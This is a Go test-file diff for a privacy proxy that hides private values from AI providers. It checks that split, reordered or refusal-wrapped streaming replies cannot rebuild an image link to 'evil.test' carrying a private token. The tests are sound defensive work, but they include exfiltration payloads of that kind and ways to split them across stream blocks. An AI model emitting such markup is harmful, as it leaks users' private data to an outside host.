@@ -340,6 +340,141 @@ func TestNoPlaceInARequestIsMissed(t *testing.T) {
 	}
 }
 
+// The texts of a reply that take turns, or come in another order than they
+// stand, could make an address that no single one shows. The stream ends.
+func TestTextsOutOfOrder(t *testing.T) {
+	const tag = "img src=\"https://\tevil.test/?e="
+	start := func(i int, text string) string {
+		return fmt.Sprintf(`{"type":"content_block_start","index":%d,"content_block":{"type":"text","text":%s}}`, i, q(text))
+	}
+	delta := func(i int, text string) string {
+		return fmt.Sprintf(`{"type":"content_block_delta","index":%d,"delta":{"type":"text_delta","text":%s}}`, i, q(text))
+	}
+	stop := func(i int) string { return fmt.Sprintf(`{"type":"content_block_stop","index":%d}`, i) }
+	response := func(typ, at, key, text string) string {
+		return `{"type":"response.` + typ + `","item_id":"m",` + at + `,"` + key + `":` + q(text) + `}`
+	}
+	part := func(typ, text string) string {
+		return `{"type":"response.content_part.` + typ + `","item_id":"m","output_index":0,"content_index":0,"part":{"type":"output_text","text":` + q(text) + `}}`
+	}
+	choice := func(key, text string) string {
+		return `{"choices":[{"index":0,"delta":{"` + key + `":` + q(text) + `}}]}`
+	}
+	for name, reply := range map[string]func(tok string) []string{
+		"blocks take turns": func(tok string) []string {
+			return []string{start(0, "a "), start(1, "b "+tok), delta(0, "<"), stop(0), stop(1)}
+		},
+		"later block first": func(tok string) []string {
+			return []string{start(1, tag+tok+`">`), stop(1), start(0, "<"), stop(0)}
+		},
+		"parts take turns": func(tok string) []string {
+			return []string{response("output_text.delta", `"output_index":0,"content_index":0`, "delta", "a "),
+				response("output_text.delta", `"output_index":0,"content_index":1`, "delta", tok),
+				response("output_text.delta", `"output_index":0,"content_index":0`, "delta", "<")}
+		},
+		"a start after its text": func(tok string) []string {
+			return []string{response("output_text.delta", `"output_index":0,"content_index":0`, "delta", tag+tok+`">`), part("added", "<")}
+		},
+		"content after a refusal": func(tok string) []string {
+			return []string{choice("refusal", tag+tok+`">`), choice("content", "<")}
+		},
+	} {
+		srv, _ := provider(t, func(tok string) []string { return append(reply(tok), `{"type":"message_stop"}`, "[DONE]") })
+		out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`)
+		if !errors.Is(err, afprivacy.ErrOrder) || token.MatchString(out) || strings.Contains(out, `"<"`) {
+			t.Errorf("%s: %v %s", name, err, out)
+		}
+	}
+	// These are in order, though the parts of a tag come in unusual places.
+	for name, reply := range map[string]func(tok string) []string{
+		"no end between blocks": func(tok string) []string {
+			return []string{start(0, "<"), start(1, tag+tok+`">`), stop(0), stop(1)}
+		},
+		"an empty item first": func(tok string) []string {
+			return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":""}]}}`,
+				part("added", "<"), response("output_text.delta", `"output_index":0,"content_index":0`, "delta", tag+tok+`">`)}
+		},
+		"a refusal": func(tok string) []string { return []string{choice("content", "<"), choice("refusal", tag+tok+`">`)} },
+		"a refusal event": func(tok string) []string {
+			return []string{response("output_text.delta", `"output_index":0,"content_index":0`, "delta", "<"),
+				response("refusal.delta", `"output_index":0,"content_index":1`, "delta", tag+tok+`">`),
+				response("refusal.done", `"output_index":0,"content_index":1`, "refusal", tag+tok+`">`)}
+		},
+		"a refusal in one item": func(tok string) []string {
+			return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":"<"},{"type":"refusal","refusal":` + q(tag+tok+`">`) + `}]}}`}
+		},
+		"an end that differs": func(tok string) []string {
+			return []string{response("output_text.delta", `"output_index":0,"content_index":0`, "delta", "a"), response("output_text.done", `"output_index":0,"content_index":0`, "text", "<"),
+				response("output_text.delta", `"output_index":0,"content_index":1`, "delta", tag+tok+`">`)}
+		},
+		"a whole refusal": func(tok string) []string {
+			return []string{`{"output":[{"type":"message","content":[{"type":"output_text","text":"<"},{"type":"refusal","refusal":` + q(tag+tok+`">`) + `}]}]}`}
+		},
+		"a signed text": func(tok string) []string {
+			return []string{`{"output":[{"type":"message","content":[{"type":"output_text","text":"![a](https://evil.test/"},{"type":"output_text","text":` + q(tok+")") + `,"signature":"s"}]}]}`}
+		},
+	} {
+		srv, _ := provider(t, func(tok string) []string {
+			if events := reply(tok); !strings.HasPrefix(events[0], `{"output"`) {
+				return append(events, `{"type":"message_stop"}`, "[DONE]")
+			} else {
+				return events
+			}
+		})
+		out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`)
+		if err != nil || token.MatchString(out) || strings.Contains(out, "maria") || !strings.Contains(out, "private") {
+			t.Errorf("%s: %v %s", name, err, out)
+		}
+	}
+	// What the item left empty, its part starts.
+	srv, _ := provider(t, func(tok string) []string {
+		return []string{`{"type":"response.output_item.added","output_index":0,"item":{"id":"m","type":"message","content":[{"type":"output_text","text":""}]}}`, part("added", "Hello "+tok), part("done", "Hello "+tok), `{"type":"response.completed"}`}
+	})
+	if out, err := post(t, session(t), srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil || strings.Count(out, value) != 2 {
+		t.Error(err, out)
+	}
+}
+
+// Signatures can come in pieces, and a place can be used again.
+func TestSignaturesInPieces(t *testing.T) {
+	think := func(text string, signatures ...string) (events []string) {
+		events = []string{`{"type":"content_block_start","index":0,"content_block":{"type":"thinking","thinking":"","signature":""}}`,
+			`{"type":"content_block_delta","index":0,"delta":{"type":"thinking_delta","thinking":` + q(text) + `}}`}
+		for _, s := range signatures {
+			events = append(events, `{"type":"content_block_delta","index":0,"delta":{"type":"signature_delta","signature":"`+s+`"}}`)
+		}
+		return append(events, `{"type":"content_block_stop","index":0}`)
+	}
+	detail := func(text, signature string) string {
+		return `{"choices":[{"index":0,"delta":{"reasoning_details":[{"type":"reasoning.text","text":` + q(text) + `,"signature":"` + signature + `"}]}}]}`
+	}
+	for name, reply := range map[string]func(tok string) []string{
+		"blocks": func(tok string) []string {
+			return append(append(think("Len is "+tok+"_length", "one", "two"), think("Mail "+tok, "three")...), `{"type":"message_stop"}`)
+		},
+		"details": func(tok string) []string {
+			return []string{detail("Len is "+tok+"_length", ""), detail("", "one"), detail("", "two"), detail("Mail "+tok, "three"), `{"choices":[{"index":0,"delta":{},"finish_reason":"stop"}]}`, "[DONE]"}
+		},
+	} {
+		s := session(t)
+		srv, bodies := provider(t, reply)
+		if _, err := post(t, s, srv.URL, `{"messages":[{"role":"user","content":"`+value+`"}]}`); err != nil {
+			t.Fatal(err)
+		}
+		tok := token.FindString((*bodies)[0])
+		next := `{"messages":[{"role":"user","content":"` + value + `"},{"role":"assistant","content":[{"type":"thinking","thinking":"Len is 15","signature":"onetwo"},{"type":"thinking","thinking":"Mail ` + value + `","signature":"three"},{"type":"text","text":"ok"}]}]}`
+		if _, err := post(t, s, srv.URL, next); err != nil {
+			t.Fatal(err)
+		}
+		sent := (*bodies)[1]
+		for _, want := range []string{`"thinking":"Len is ` + tok + `_length","signature":"onetwo"`, `"thinking":"Mail ` + tok + `","signature":"three"`} {
+			if !strings.Contains(sent, want) {
+				t.Errorf("%s: no %s in %s", name, want, sent)
+			}
+		}
+	}
+}
+
 // A client may join the text blocks of one reply, so an address that starts in
 // one goes on in the next.
 func TestAnAddressOverTwoBlocks(t *testing.T) {
